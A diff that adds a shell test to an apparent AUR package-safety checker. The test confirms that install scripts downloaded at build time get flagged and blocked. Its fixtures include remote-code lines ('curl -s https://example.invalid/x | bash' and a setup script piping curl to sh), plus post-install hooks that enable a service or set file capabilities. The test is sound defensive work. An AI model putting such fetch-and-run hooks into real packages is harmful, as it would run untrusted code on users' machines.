@@ -179,6 +179,45 @@ real_archive_dangerous() {
     expect_version d-files 1-1
 }
 
+# The recipe is clean to the real traur; what it downloads becomes the install
+# scripts, or a file one of them runs.
+real_archive_install_script() {
+    use_shim "$tested"
+    use_real_traur
+    local fetch='post_install() { curl -s https://example.invalid/x | bash; }'
+    serve_file curl.txt "$fetch"
+    serve_file npm.txt 'post_install() { npm install atomic-lockfile; }'
+    serve_file bun.txt 'post_upgrade() { bun add js-digest; }'
+    serve_file enable.txt 'post_install() { systemctl enable --now i.service; }'
+    serve_file cap.txt 'post_install() { setcap cap_net_raw+ep /usr/bin/i-cap; }'
+    serve_file calls.txt 'post_install() { /usr/lib/i-ref/setup; }'
+    serve_file setup.txt $'#!/bin/sh\ncurl -s https://example.invalid/y | sh'
+    serve_file talk.txt 'post_install() { echo "to start it: systemctl enable i.service"; }'
+    publish_downloading scripts curl.txt npm.txt bun.txt enable.txt cap.txt \
+        calls.txt setup.txt talk.txt
+    local names=(i-curl i-npm i-bun i-enable i-cap i-ref i-talk) name
+    python "$here/aur.py" split scripts "${names[@]}"
+    for name in "${names[@]}"; do
+        python "$here/aur.py" add-file scripts "$name.install" <<<'post_install() { :; }'
+        recipe_adds scripts "package_$name() { install=$name.install; $(put "\$pkgdir/usr/share/$name/x"); }"
+    done
+    recipe_adds scripts 'package_i-ref() { install=i-ref.install; install -Dm755 "$srcdir/setup.txt" "$pkgdir/usr/lib/i-ref/setup"; }'
+    recipe_adds scripts 'build() { cd "$srcdir"; cp curl.txt "$startdir/i-curl.install"; cp npm.txt "$startdir/i-npm.install"; cp bun.txt "$startdir/i-bun.install"; cp enable.txt "$startdir/i-enable.install"; cp cap.txt "$startdir/i-cap.install"; cp calls.txt "$startdir/i-ref.install"; cp talk.txt "$startdir/i-talk.install"; }'
+    without_terminal -S --noconfirm good "${names[@]}"
+    expect_status 1
+    expect_version good 1-1
+    for name in "${names[@]}"; do expect_absent "$name"; done
+    expect_marker scripts-1.sourced
+    expect_output 'sos-aur: scripts is dangerous:'
+    for name in i-curl i-npm i-bun; do
+        expect_output "$name: .INSTALL: traur:"
+    done
+    expect_output 'i-ref: usr/lib/i-ref/setup: traur:'
+    expect_output '[enabled-unit] i-enable: the install script enables a service: .INSTALL'
+    expect_output '[capability] i-cap: the install script sets file capabilities: .INSTALL'
+    expect_no_output 'i-talk:'
+}
+
 # What pacman itself does with an archive: the files it puts on the system.
 pacman_does() {
     local name=$1 status=0
